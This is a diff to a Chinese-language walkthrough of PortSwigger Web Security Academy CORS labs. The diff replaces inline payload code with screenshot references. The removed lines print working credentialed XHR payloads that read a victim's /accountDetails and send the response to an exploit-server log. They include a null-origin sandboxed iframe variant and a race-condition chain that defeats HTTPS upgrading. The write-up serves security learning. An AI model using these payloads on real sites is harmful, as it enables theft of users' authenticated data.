@@ -37,31 +37,11 @@ TocOpen = false
 
 ![03.png](03.png)
 
-在 Burp 中查看这个请求的响应，发现返回了：
-
-```http
-Access-Control-Allow-Credentials: true
-```
-
-同时 `Access-Control-Allow-Origin` 会跟随请求里的 `Origin` 变化，说明服务端信任任意来源：
+在 Burp 中查看这个请求的响应，返回了 `Access-Control-Allow-Credentials: true`；同时 `Access-Control-Allow-Origin` 会跟随请求里的 `Origin` 变化，说明服务端信任任意来源：
 
 ![04.png](04.png)
 
 在 exploit server 中构造页面，让受害者浏览器带着 Cookie 请求 `/accountDetails`，再把响应外带到日志：
-
-```html
-<script>
-var req = new XMLHttpRequest();
-req.onload = reqListener;
-req.open('get', 'https://YOUR-LAB-ID.web-security-academy.net/accountDetails', true);
-req.withCredentials = true;
-req.send();
-
-function reqListener() {
-    location = 'https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net/log?key=' + this.responseText;
-}
-</script>
-```
 
 ![05.png](05.png)
 
@@ -91,21 +71,7 @@ function reqListener() {
 
 ![11.png](11.png)
 
-根据题目提示，需要让请求的 `Origin` 变成 `null`。这里使用带 `sandbox` 的 iframe，并通过 `data:text/html` 加载脚本；沙箱没有 `allow-same-origin`，所以脚本的 Origin 是 `null`：
-
-```html
-<iframe sandbox="allow-scripts allow-top-navigation allow-forms" src="data:text/html,<script>
-var req = new XMLHttpRequest();
-req.onload = reqListener;
-req.open('get', 'https://YOUR-LAB-ID.web-security-academy.net/accountDetails', true);
-req.withCredentials = true;
-req.send();
-
-function reqListener() {
-    location = 'https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net/log?key=' + this.responseText;
-}
-</script>"></iframe>
-```
+根据题目提示，需要让请求的 `Origin` 变成 `null`。这里使用带 `sandbox` 的 iframe，并通过 `data:text/html` 加载脚本；沙箱没有 `allow-same-origin`，所以脚本的 Origin 是 `null`。具体 payload 如图：
 
 ![12.png](12.png)
 
@@ -121,13 +87,7 @@ function reqListener() {
 
 ![15.png](15.png)
 
-一开始的思路和前面一样：把 XHR payload 编码后放进 `productId`，再用 `location.href` 跳到 HTTP 的 stock 子域：
-
-```html
-<script>
-location.href = "http://stock.YOUR-LAB-ID.web-security-academy.net/?productId=...&storeId=1";
-</script>
-```
+一开始的思路和前面一样：把 XHR payload 编码后放进 `productId`，再用 `location.href` 跳到 HTTP 的 stock 子域。实际使用的 payload 如图：
 
 ![16.png](16.png)
 
@@ -152,35 +112,11 @@ location.href = "http://stock.YOUR-LAB-ID.web-security-academy.net/?productId=..
 5. `history.back()` 在 tab 的 `PendingEntry` 里留下 back/forward 导航；HTTPS 升级拦截器看到这个 pending entry，跳过升级；而 navigation throttle 检查的是顶层导航自身的 transition，认为它不是 back/forward，因此也不会弹出“继续访问 HTTP”的警告；
 6. stock 页面最终以 HTTP 加载，XSS 执行，读取 `/accountDetails` 并外带。
 
-完整 payload：
-
-```html
-<script>
-    var xss = "http://stock.YOUR-LAB-ID.web-security-academy.net/?productId=4<script>var req = new XMLHttpRequest(); req.onload = reqListener; req.open('get','https://YOUR-LAB-ID.web-security-academy.net/accountDetails',true); req.withCredentials = true;req.send();function reqListener() {location='https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net/log?key='%2bthis.responseText; };%3c/script>&storeId=1";
-    if (window == top && location.search == '?race') {
-        var f = document.createElement('iframe');
-        f.src = '/exploit?a';
-        document.documentElement.appendChild(f);
-        onload = function() {
-            setTimeout(function() {
-                f.onload = function() {
-                    f.onload = null;
-                    location = xss;
-                    f.contentWindow.history.back();
-                };
-                f.contentWindow.location = '/exploit?b';
-            }, 50);
-        };
-    } else if (window == top) {
-        var w = window.open(xss);
-        setTimeout(function() { w.location = '/exploit?race'; }, 3000);
-    }
-</script>
-```
+更新后的完整 payload 如图：
 
 ![19.png](19.png)
 
-将 payload 里的 `YOUR-LAB-ID` 和 `YOUR-EXPLOIT-SERVER-ID` 换成当前 Lab 的值，点击 **Store** 后交付给受害者。Access log 中可以看到 `/exploit?race`、`/exploit?a`、`/exploit?b`，以及最终的 `/log?key=...`：
+按图中的结构，把 LAB-ID 和 exploit server 地址换成当前 Lab 的值，点击 **Store** 后交付给受害者。Access log 中可以看到 `/exploit?race`、`/exploit?a`、`/exploit?b`，以及最终的 `/log?key=...`：
 
 ![20.png](20.png)
 
